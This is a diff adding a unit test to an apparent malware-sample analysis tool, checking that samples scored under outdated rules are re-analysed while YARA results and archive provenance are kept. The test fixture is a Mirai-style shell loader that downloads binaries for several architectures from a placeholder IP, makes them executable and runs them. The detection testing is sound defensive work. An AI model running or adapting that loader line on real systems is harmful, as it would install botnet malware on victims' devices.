@@ -599,6 +599,25 @@ class Store(unittest.TestCase):
         saved = json.loads(self.h.db.execute("SELECT analysis FROM samples WHERE sha256=?", (sha,)).fetchone()[0])
         self.assertIn("Mirai-style IoT botnet", saved["families"])
 
+    def test_files_analysed_by_older_rules_are_reanalysed_in_the_background(self):
+        loader = b"#!/bin/sh\ncd /tmp\nfor a in arm mips x86; do wget http://203.0.113.50/bins/mirai.$a; chmod 777 mirai.$a; ./mirai.$a; done\n"
+        ok, sha = self.h.add_sample(loader, {"ip": "203.0.113.50"}, quiet=True)
+        self.assertTrue(ok)
+        yara = {"matches": [{"rule": "kept"}], "scan_status": "complete"}
+        old = {"sha256": sha, "families": [], "score": 25, "rules_version": "older", "yara": yara,
+               "from_archives": [{"sha256": "b" * 64, "path": "x"}]}
+        self.h.db.execute("UPDATE samples SET analysis=? WHERE sha256=?", (json.dumps(old), sha))
+        self.h.db.commit()
+        self.assertEqual(self.h.reanalyze_stale(pause=0), 1)
+        row = self.h.samples()["samples"][0]
+        self.assertIn("Mirai-style IoT botnet", row["families"])
+        self.assertGreaterEqual(row["score"], 60)
+        saved = json.loads(self.h.db.execute("SELECT analysis FROM samples WHERE sha256=?", (sha,)).fetchone()[0])
+        self.assertEqual(saved["rules_version"], ha.RULES_VERSION)
+        self.assertEqual(saved["yara"], yara)                      # kept, not rescanned
+        self.assertEqual(saved["from_archives"], old["from_archives"])
+        self.assertEqual(self.h.reanalyze_stale(pause=0), 0)       # current rules: nothing to do
+
     def test_sample_limits_and_bad_hashes(self):
         self.assertFalse(self.h.add_sample(b"", {})[0])
         self.assertFalse(self.h.add_sample(b"x" * (ha.MAX_SAMPLE + 1), {})[0])
